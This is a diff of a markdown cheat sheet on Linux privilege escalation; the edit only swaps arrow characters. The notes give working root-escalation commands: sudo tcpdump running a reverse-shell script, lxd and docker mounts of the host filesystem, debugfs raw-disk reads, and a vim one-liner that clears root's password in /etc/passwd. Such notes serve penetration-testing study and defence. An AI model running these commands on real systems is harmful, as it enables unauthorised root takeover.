@@ -121,9 +121,9 @@ searchsploit <kernel version>
 **Sudo rights abuse**: `sudo -l` reveals NOPASSWD entries. Loosely-specified commands can be abused via built-in features, e.g. `sudo tcpdump ... -z /tmp/.test -Z root` runs `.test` (a reverse-shell script) as root via the `postrotate-command` option. **Always use absolute paths in sudoers** to prevent PATH abuse.
 
 **Privileged groups**:
-- `lxd`/`lxc`: import an Alpine/Ubuntu image, `lxc init <image> r00t -c security.privileged=true`, mount host `/` into the container (`lxc config device add r00t mydev disk source=/ path=/mnt/root recursive=true`), `lxc exec r00t /bin/sh` → root on host via `/mnt/root`. Can also abuse an existing unsecured container template left on disk.
+- `lxd`/`lxc`: import an Alpine/Ubuntu image, `lxc init <image> r00t -c security.privileged=true`, mount host `/` into the container (`lxc config device add r00t mydev disk source=/ path=/mnt/root recursive=true`), `lxc exec r00t /bin/sh` -> root on host via `/mnt/root`. Can also abuse an existing unsecured container template left on disk.
 - `docker`: `docker run -v /root:/mnt -it ubuntu` mounts host dir, retrieve/add SSH keys. If the docker socket (`/var/run/docker.sock` or inside a container at a custom path) is writable even without group membership: `docker -H unix:///var/run/docker.sock run -v /:/mnt --rm -it ubuntu chroot /mnt bash`.
-- `disk`: full `/dev` access → `debugfs` to read the filesystem as root.
+- `disk`: full `/dev` access -> `debugfs` to read the filesystem as root.
 - `adm`: read-only access to `/var/log`: info gathering, not direct root.
 
 **Capabilities**: `getcap` enumerates set capabilities; `cap_dac_override` on `/usr/bin/vim.basic` lets you bypass file permission checks: `echo -e ':%s/^root:[^:]*:/root::/\nwq!' | /usr/bin/vim.basic -es /etc/passwd` clears root's password field, then `su` with no password.
